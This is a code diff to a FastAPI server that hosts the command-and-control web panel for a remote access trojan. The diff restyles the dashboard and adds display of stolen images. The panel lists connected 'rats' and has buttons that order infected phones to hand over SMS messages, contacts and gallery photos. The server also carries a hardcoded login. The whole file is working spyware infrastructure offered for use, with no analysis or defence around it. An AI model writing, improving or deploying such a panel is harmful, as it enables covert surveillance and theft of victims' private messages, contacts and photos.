@@ -6,47 +6,106 @@ from pydantic import BaseModel
 
 app = FastAPI()
 
-# ⚠️ CHANGE YOUR LOGIN HERE
+# ⚠️ YOUR LOGIN
 USERNAME = "admin"
 PASSWORD = "SuperSecretPassword123"
 
 active_rats = {}
 active_panels = set()
 
-# The HTML Web Panel
 HTML_PANEL = """
 <!DOCTYPE html>
 <html>
 <head>
-    <title>System Panel</title>
+    <title>C2 Dashboard</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
     <style>
-        body { background: #111; color: #0f0; font-family: monospace; padding: 20px; }
-        #login { display: block; }
-        #dashboard { display: none; }
-        input { padding: 10px; margin: 5px 0; background: #222; border: 1px solid #0f0; color: #0f0; }
-        button { padding: 10px; background: #333; color: #0f0; border: 1px solid #0f0; cursor: pointer; }
-        .device { padding: 15px; margin: 10px 0; border: 1px solid #333; background: #1a1a1a; }
-        .dot { height: 14px; width: 14px; border-radius: 50%; display: inline-block; margin-right: 10px; }
-        .green { background-color: #0f0; box-shadow: 0 0 10px #0f0; }
-        .red { background-color: #f00; box-shadow: 0 0 10px #f00; }
-        .btn-group { margin-top: 10px; }
-        .btn-group button { margin-right: 5px; padding: 5px 10px; font-size: 12px; }
-        #output { white-space: pre-wrap; background: #000; padding: 10px; margin-top: 20px; border: 1px solid #333;}
+        :root {
+            --bg: #0a0a0c;
+            --panel: #121217;
+            --border: #2a2a35;
+            --text: #e0e0e0;
+            --accent: #00ff41;
+            --danger: #ff3333;
+        }
+        body { 
+            background-color: var(--bg); 
+            color: var(--text); 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            margin: 0; padding: 20px; 
+        }
+        h2, h3 { color: var(--accent); font-weight: 400; letter-spacing: 1px; }
+        #login { 
+            max-width: 300px; margin: 100px auto; background: var(--panel); 
+            padding: 30px; border-radius: 8px; border: 1px solid var(--border); 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+        input { 
+            width: 100%; padding: 12px; margin: 10px 0; background: #000; 
+            border: 1px solid var(--border); color: var(--accent); 
+            border-radius: 4px; box-sizing: border-box; font-family: monospace;
+        }
+        input:focus { outline: none; border-color: var(--accent); box-shadow: 0 0 8px rgba(0,255,65,0.2); }
+        button { 
+            width: 100%; padding: 12px; background: transparent; color: var(--accent); 
+            border: 1px solid var(--accent); border-radius: 4px; cursor: pointer; 
+            font-weight: bold; text-transform: uppercase; transition: 0.2s;
+        }
+        button:hover { background: var(--accent); color: #000; box-shadow: 0 0 15px var(--accent); }
+        
+        #dashboard { display: none; max-width: 1000px; margin: 0 auto; }
+        .grid { display: grid; grid-template-columns: 1fr; gap: 20px; }
+        @media(min-width: 768px) { .grid { grid-template-columns: 300px 1fr; } }
+        
+        .device-card { 
+            background: var(--panel); border: 1px solid var(--border); 
+            border-radius: 8px; padding: 20px; margin-bottom: 15px;
+        }
+        .device-header { display: flex; align-items: center; margin-bottom: 15px; }
+        .dot { height: 12px; width: 12px; border-radius: 50%; margin-right: 10px; }
+        .green { background-color: var(--accent); box-shadow: 0 0 10px var(--accent); }
+        .red { background-color: var(--danger); box-shadow: 0 0 10px var(--danger); }
+        
+        .btn-group { display: flex; flex-direction: column; gap: 10px; }
+        .btn-group button { width: 100%; padding: 8px; font-size: 12px; }
+        
+        #output-box { 
+            background: #000; border: 1px solid var(--border); border-radius: 8px; 
+            padding: 20px; font-family: 'Courier New', Courier, monospace; 
+            font-size: 14px; color: var(--accent); white-space: pre-wrap; 
+            min-height: 400px; overflow-y: auto; box-shadow: inset 0 0 20px rgba(0,0,0,0.8);
+        }
+        .output-header { display: flex; justify-content: space-between; margin-bottom: 10px; }
+        .clear-btn { width: auto; padding: 5px 15px; font-size: 12px; border-color: var(--danger); color: var(--danger); }
+        .clear-btn:hover { background: var(--danger); color: #fff; box-shadow: 0 0 15px var(--danger); }
+        
+        #image-display { max-width: 100%; border-radius: 4px; margin-top: 15px; display: none; border: 1px solid var(--border); }
     </style>
 </head>
 <body>
     <div id="login">
-        <h2>System Login</h2>
-        <input type="text" id="user" placeholder="Username"><br>
-        <input type="password" id="pass" placeholder="Password"><br>
-        <button onclick="doLogin()">Login</button>
+        <h2 style="text-align:center; margin-top:0;">C2 ACCESS</h2>
+        <input type="text" id="user" placeholder="Username">
+        <input type="password" id="pass" placeholder="Password">
+        <button onclick="doLogin()">Initialize Connection</button>
     </div>
 
     <div id="dashboard">
-        <h2>Live Connections</h2>
-        <div id="devices"></div>
-        <h3>Data Output</h3>
-        <div id="output">Waiting for data...</div>
+        <h2>Command & Control</h2>
+        <div class="grid">
+            <div>
+                <h3>Active Nodes</h3>
+                <div id="devices"></div>
+            </div>
+            <div>
+                <div class="output-header">
+                    <h3>Terminal Output</h3>
+                    <button class="clear-btn" onclick="clearOutput()">Clear</button>
+                </div>
+                <div id="output-box">Waiting for data...</div>
+                <img id="image-display" src="">
+            </div>
+        </div>
     </div>
 
     <script>
@@ -67,7 +126,7 @@ HTML_PANEL = """
                     document.getElementById('dashboard').style.display = 'block';
                     connectWS();
                 } else {
-                    alert("Login failed");
+                    alert("Access Denied");
                 }
             });
         }
@@ -81,7 +140,15 @@ HTML_PANEL = """
                 if(msg.type === "device_list") {
                     renderDevices(msg.devices);
                 } else if (msg.type === "output") {
-                    document.getElementById('output').innerText = "[DATA RECEIVED]\\n" + msg.data;
+                    let box = document.getElementById('output-box');
+                    box.innerText = msg.data;
+                    document.getElementById('image-display').style.display = 'none';
+                } else if (msg.type === "gallery") {
+                    let box = document.getElementById('output-box');
+                    box.innerText = "[+] IMAGE RECEIVED";
+                    let img = document.getElementById('image-display');
+                    img.src = "data:image/jpeg;base64," + msg.image;
+                    img.style.display = 'block';
                 }
             };
         }
@@ -91,13 +158,16 @@ HTML_PANEL = """
             container.innerHTML = "";
             devices.forEach(dev => {
                 let div = document.createElement('div');
-                div.className = 'device';
+                div.className = 'device-card';
                 div.innerHTML = `
-                    <div><span class="dot ${dev.online ? 'green' : 'red'}"></span> <b>${dev.id}</b></div>
+                    <div class="device-header">
+                        <span class="dot ${dev.online ? 'green' : 'red'}"></span> 
+                        <b>ID: ${dev.id}</b>
+                    </div>
                     <div class="btn-group">
-                        <button onclick="sendCmd('${dev.id}', 'get_sms')">Get SMS</button>
-                        <button onclick="sendCmd('${dev.id}', 'get_contacts')">Get Contacts</button>
-                        <button onclick="sendCmd('${dev.id}', 'get_gallery')">Get Gallery</button>
+                        <button onclick="sendCmd('${dev.id}', 'get_sms')">📱 Get SMS</button>
+                        <button onclick="sendCmd('${dev.id}', 'get_contacts')">👤 Get Contacts</button>
+                        <button onclick="sendCmd('${dev.id}', 'get_gallery')">🖼️ Get Gallery</button>
                     </div>
                 `;
                 container.appendChild(div);
@@ -105,10 +175,18 @@ HTML_PANEL = """
         }
 
         function sendCmd(deviceId, action) {
-            document.getElementById('output').innerText = "Requesting " + action + " from " + deviceId + "...";
+            let box = document.getElementById('output-box');
+            box.innerText = "[*] Requesting " + action + " from " + deviceId + "...";
+            document.getElementById('image-display').style.display = 'none';
+            
             if(ws && ws.readyState === WebSocket.OPEN) {
                 ws.send(JSON.stringify({type: "command", target: deviceId, action: action}));
             }
+        }
+
+        function clearOutput() {
+            document.getElementById('output-box').innerText = "Waiting for data...";
+            document.getElementById('image-display').style.display = 'none';
         }
     </script>
 </body>
@@ -146,7 +224,6 @@ async def handle_ws(websocket: WebSocket, client_type: str):
         except WebSocketDisconnect:
             active_panels.remove(websocket)
     else:
-        # It's a RAT connecting
         device_id = client_type
         active_rats[device_id] = websocket
         await broadcast_device_list()
